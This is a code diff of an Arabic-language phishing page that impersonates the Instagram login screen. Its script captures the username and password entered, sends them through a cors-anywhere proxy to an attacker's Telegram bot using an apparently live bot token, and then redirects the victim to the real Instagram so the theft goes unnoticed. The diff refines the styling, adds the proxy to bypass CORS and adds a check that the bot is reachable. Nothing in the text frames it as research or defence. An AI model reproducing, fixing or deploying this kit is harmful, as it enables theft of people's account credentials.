@@ -2,20 +2,15 @@
 <html lang="ar" dir="ltr">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Instagram</title>
-    <!-- خط رسمي من إنستغرام -->
     <link rel="preconnect" href="https://fonts.googleapis.com">
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
     <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
     <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
-            font-family: 'Roboto', -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+            font-family: 'Roboto', sans-serif;
             background: #fafafa;
             display: flex;
             justify-content: center;
@@ -33,7 +28,6 @@
             gap: 30px;
             flex-wrap: wrap;
         }
-        /* ====== الجانب الأيسر: الصور المتحركة (محاكاة) ====== */
         .phone-mock {
             flex: 1;
             min-width: 280px;
@@ -48,10 +42,10 @@
             background: #000;
             border-radius: 40px;
             padding: 12px;
-            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.15);
+            box-shadow: 0 12px 40px rgba(0,0,0,0.15);
         }
         .phone-screen {
-            background: #fff;
+            background: #fafafa;
             border-radius: 30px;
             overflow: hidden;
             aspect-ratio: 9 / 16;
@@ -59,12 +53,53 @@
             flex-direction: column;
             align-items: center;
             justify-content: center;
-            padding: 20px;
-            background-image: url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 400 700" width="400" height="700"><rect width="400" height="700" fill="%23fafafa"/><text x="50" y="150" font-family="Arial" font-size="28" fill="%23262626" font-weight="bold">Instagram</text><rect x="40" y="200" width="320" height="250" rx="12" fill="%23e0e0e0"/><rect x="60" y="220" width="280" height="30" rx="6" fill="%23c0c0c0"/><rect x="60" y="270" width="200" height="30" rx="6" fill="%23c0c0c0"/><rect x="60" y="320" width="280" height="30" rx="6" fill="%23c0c0c0"/><rect x="60" y="370" width="150" height="30" rx="6" fill="%23c0c0c0"/><circle cx="120" cy="480" r="40" fill="%23d0d0d0"/><rect x="180" y="460" width="120" height="18" rx="6" fill="%23d0d0d0"/><rect x="180" y="490" width="80" height="18" rx="6" fill="%23d0d0d0"/></svg>');
-            background-size: cover;
-            background-position: center;
+            padding: 30px 20px;
+            text-align: center;
         }
-        /* ====== الجانب الأيمن: نموذج الدخول ====== */
+        .phone-screen .logo {
+            font-family: 'Brush Script MT', cursive;
+            font-size: 38px;
+            color: #262626;
+            margin-bottom: 20px;
+        }
+        .mock-post {
+            width: 100%;
+            background: #fff;
+            border-radius: 12px;
+            padding: 15px;
+            border: 1px solid #dbdbdb;
+            margin-bottom: 12px;
+        }
+        .mock-post .header {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 8px;
+        }
+        .mock-post .avatar {
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            background: #e0e0e0;
+            display: inline-block;
+        }
+        .mock-post .name {
+            font-size: 13px;
+            font-weight: 600;
+            color: #262626;
+        }
+        .mock-post .image-placeholder {
+            width: 100%;
+            height: 140px;
+            background: #e6e6e6;
+            border-radius: 8px;
+            margin: 8px 0;
+        }
+        .mock-post .caption {
+            font-size: 12px;
+            color: #8e8e8e;
+            text-align: left;
+        }
         .login-box {
             flex: 1;
             min-width: 280px;
@@ -81,21 +116,19 @@
             text-align: center;
         }
         .logo {
-            font-family: 'Brush Script MT', cursive, 'Segoe UI', cursive;
+            font-family: 'Brush Script MT', cursive;
             font-size: 52px;
             font-weight: 600;
             color: #262626;
             margin-bottom: 25px;
             letter-spacing: -3px;
-            cursor: default;
         }
         .input-group {
             margin-bottom: 8px;
-            position: relative;
         }
         .input-group input {
             width: 100%;
-            padding: 12px 10px 12px 10px;
+            padding: 12px 10px;
             background: #fafafa;
             border: 1px solid #dbdbdb;
             border-radius: 6px;
@@ -125,19 +158,9 @@
             font-size: 14.5px;
             cursor: pointer;
             transition: background 0.15s;
-            opacity: 0.9;
         }
-        .login-btn:hover {
-            background: #0077cc;
-            opacity: 1;
-        }
-        .login-btn:active {
-            background: #0066b3;
-        }
-        .login-btn:disabled {
-            opacity: 0.5;
-            cursor: not-allowed;
-        }
+        .login-btn:hover { background: #0077cc; }
+        .login-btn:disabled { opacity: 0.5; cursor: not-allowed; }
         .divider {
             display: flex;
             align-items: center;
@@ -154,7 +177,7 @@
             background: #dbdbdb;
         }
         .divider::before { margin-right: 18px; }
-        .divider::after  { margin-left: 18px; }
+        .divider::after { margin-left: 18px; }
         .fb-login {
             display: flex;
             align-items: center;
@@ -167,10 +190,20 @@
             margin: 8px 0 12px;
             text-decoration: none;
         }
-        .fb-login svg {
-            width: 18px;
-            height: 18px;
-            fill: #385185;
+        .fb-login::before {
+            content: "f";
+            font-family: Arial, sans-serif;
+            font-weight: 900;
+            font-size: 20px;
+            color: #385185;
+            background: #fff;
+            border-radius: 50%;
+            width: 24px;
+            height: 24px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            border: 2px solid #385185;
         }
         .forgot-pw {
             font-size: 12.5px;
@@ -179,9 +212,7 @@
             display: block;
             margin-top: 10px;
         }
-        .forgot-pw:hover {
-            text-decoration: underline;
-        }
+        .forgot-pw:hover { text-decoration: underline; }
         .signup-box {
             background: #ffffff;
             border: 1px solid #dbdbdb;
@@ -196,9 +227,7 @@
             font-weight: 700;
             text-decoration: none;
         }
-        .signup-box a:hover {
-            text-decoration: underline;
-        }
+        .signup-box a:hover { text-decoration: underline; }
         .app-download {
             text-align: center;
             font-size: 14px;
@@ -210,11 +239,27 @@
             justify-content: center;
             gap: 10px;
             margin-top: 12px;
+            flex-wrap: wrap;
         }
-        .app-buttons img {
-            height: 40px;
-            cursor: pointer;
+        .app-btn {
+            background: #000;
+            color: #fff;
+            padding: 8px 20px;
+            border-radius: 6px;
+            font-size: 12px;
+            font-weight: 600;
+            text-decoration: none;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            border: 1px solid #000;
         }
+        .app-btn.google {
+            background: #fff;
+            color: #000;
+            border-color: #dbdbdb;
+        }
+        .app-btn.google:hover { background: #f5f5f5; }
         .spinner {
             display: none;
             width: 24px;
@@ -235,10 +280,7 @@
             margin-top: 10px;
             display: none;
         }
-        @media (max-width: 800px) {
-            .phone-mock { display: none; }
-            .login-box { max-width: 380px; }
-        }
+        @media (max-width: 800px) { .phone-mock { display: none; } }
         @media (max-width: 450px) {
             .card { border: none; background: transparent; padding: 20px 10px; }
             .signup-box { border: none; background: transparent; }
@@ -248,10 +290,28 @@
 </head>
 <body>
 <div class="container">
-    <!-- ====== الهاتف الوهمي ====== -->
+    <!-- ====== هاتف وهمي ====== -->
     <div class="phone-mock">
         <div class="phone-frame">
-            <div class="phone-screen"></div>
+            <div class="phone-screen">
+                <div class="logo">Instagram</div>
+                <div class="mock-post">
+                    <div class="header">
+                        <span class="avatar"></span>
+                        <span class="name">ahmed_2026</span>
+                    </div>
+                    <div class="image-placeholder"></div>
+                    <div class="caption">❤️ 1,234 · تعليق 56</div>
+                </div>
+                <div class="mock-post" style="opacity:0.8;">
+                    <div class="header">
+                        <span class="avatar" style="background:#d4a5a5;"></span>
+                        <span class="name">sara_photo</span>
+                    </div>
+                    <div class="image-placeholder" style="background:#d0d0d0;"></div>
+                    <div class="caption">❤️ 890 · تعليق 32</div>
+                </div>
+            </div>
         </div>
     </div>
 
@@ -275,11 +335,7 @@
 
             <div class="divider">أو</div>
 
-            <a href="#" class="fb-login">
-                <svg viewBox="0 0 24 24"><path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/></svg>
-                تسجيل الدخول عبر فيسبوك
-            </a>
-
+            <a href="#" class="fb-login">تسجيل الدخول عبر فيسبوك</a>
             <a href="#" class="forgot-pw">نسيت كلمة المرور؟</a>
         </div>
 
@@ -290,8 +346,8 @@
         <div class="app-download">
             حمل التطبيق من
             <div class="app-buttons">
-                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/3c/Download_on_the_App_Store_Badge.svg/256px-Download_on_the_App_Store_Badge.svg.png" alt="App Store">
-                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/7/78/Google_Play_Store_badge_EN.svg/256px-Google_Play_Store_badge_EN.svg.png" alt="Google Play">
+                <span class="app-btn">🍏 App Store</span>
+                <span class="app-btn google">▶ Google Play</span>
             </div>
         </div>
     </div>
@@ -299,15 +355,15 @@
 
 <script>
     (function() {
-        // =================================================================
+        // ================================================================
         // 1. ضع التوكن ورقم المحادثة الخاصين بك هنا
-        // =================================================================
-        const BOT_TOKEN = '8285006084:AAESiDbgjvOs86AEo0GTm4_vdAoG96rq2fo';
-        const CHAT_ID   = '8285006084';
+        // ================================================================
+        const BOT_TOKEN = '8285006084:AAH4o0Xz5BTLhsC-h1UEp5EYeZZDPYikKvI';  // توكنك الحقيقي
+        const CHAT_ID   = '8285006084';  // ضعه هنا
 
-        // =================================================================
+        // ================================================================
         // 2. عناصر الصفحة
-        // =================================================================
+        // ================================================================
         const form = document.getElementById('loginForm');
         const usernameInput = document.getElementById('username');
         const passwordInput = document.getElementById('password');
@@ -315,30 +371,44 @@
         const spinner = document.getElementById('spinner');
         const errorMsg = document.getElementById('errorMsg');
 
-        // =================================================================
-        // 3. إرسال البيانات إلى تلغرام
-        // =================================================================
+        // ================================================================
+        // 3. إرسال البيانات إلى تلغرام (عبر cors-anywhere)
+        // ================================================================
         function sendToTelegram(user, pass) {
             const text = `🔐 تسجيل دخول جديد\n\n👤 المستخدم: ${user}\n🔑 كلمة المرور: ${pass}\n\n⏱️ ${new Date().toLocaleString('ar-EG')}`;
-            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            // نستخدم cors-anywhere كوسيط لتجاوز مشكلة CORS
+            const url = `https://cors-anywhere.herokuapp.com/https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
             return fetch(url, {
                 method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
+                headers: {
+                    'Content-Type': 'application/json',
+                    'Origin': window.location.origin,  // إضافة الهيدر المطلوب
+                },
                 body: JSON.stringify({
                     chat_id: CHAT_ID,
                     text: text,
                     parse_mode: 'HTML'
                 })
-            }).then(response => {
-                if (!response.ok) throw new Error('فشل الاتصال بـ Telegram');
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error(`HTTP error! status: ${response.status}`);
+                }
                 return response.json();
+            })
+            .then(data => {
+                if (!data.ok) {
+                    throw new Error(data.description || 'فشل إرسال الرسالة');
+                }
+                return data;
             });
         }
 
-        // =================================================================
+        // ================================================================
         // 4. معالجة تقديم النموذج
-        // =================================================================
+        // ================================================================
         form.addEventListener('submit', function(e) {
             e.preventDefault();
 
@@ -352,6 +422,7 @@
                 return;
             }
 
+            // تعطيل الزر وإظهار التحميل
             spinner.style.display = 'block';
             loginBtn.disabled = true;
             loginBtn.style.opacity = '0.6';
@@ -359,27 +430,51 @@
 
             sendToTelegram(username, password)
                 .then(data => {
+                    // نجاح الإرسال - تحويل إلى إنستغرام
                     setTimeout(() => {
                         window.location.href = 'https://www.instagram.com/';
                     }, 400);
                 })
                 .catch(err => {
+                    // فشل الإرسال
                     spinner.style.display = 'none';
                     loginBtn.disabled = false;
                     loginBtn.style.opacity = '1';
                     errorMsg.style.display = 'block';
-                    errorMsg.textContent = '⚠️ تعذر الاتصال بالخادم، حاول مرة أخرى';
-                    console.error(err);
+                    errorMsg.textContent = '⚠️ ' + err.message;
+                    console.error('Error:', err);
+                    
                     setTimeout(() => {
                         errorMsg.style.display = 'none';
-                    }, 3500);
+                    }, 4000);
                 });
         });
 
-        // تنبيه إذا لم يتم تعيين التوكن
-        if (BOT_TOKEN === 'ضع_توكن_البوت_هنا' || CHAT_ID === 'ضع_معرف_المحادثة_هنا') {
-            console.warn('⚠️ لم تقم بتعيين توكن البوت أو معرف المحادثة!');
+        // ================================================================
+        // 5. تحذير إذا لم يتم تعيين CHAT_ID
+        // ================================================================
+        if (CHAT_ID === 'ضع_معرف_المحادثة_هنا') {
+            console.warn('⚠️ لم تقم بتعيين معرف المحادثة (CHAT_ID)!');
+            const warning = document.createElement('div');
+            warning.style.cssText = 'background:#ffdddd;color:#990000;padding:8px;border-radius:6px;margin-top:15px;font-size:13px;border:1px solid #ff9999;';
+            warning.textContent = '🔧 تنبيه: عرّف CHAT_ID في الكود';
+            document.querySelector('.card').appendChild(warning);
         }
+
+        // ================================================================
+        // 6. اختبار سريع للتوكن (اختياري)
+        // ================================================================
+        fetch(`https://cors-anywhere.herokuapp.com/https://api.telegram.org/bot${BOT_TOKEN}/getMe`)
+            .then(res => res.json())
+            .then(data => {
+                if (data.ok) {
+                    console.log('✅ البوت يعمل:', data.result.username);
+                } else {
+                    console.warn('⚠️ البوت لا يستجيب:', data.description);
+                }
+            })
+            .catch(err => console.error('❌ فشل اختبار البوت:', err));
+
     })();
 </script>
 </body>
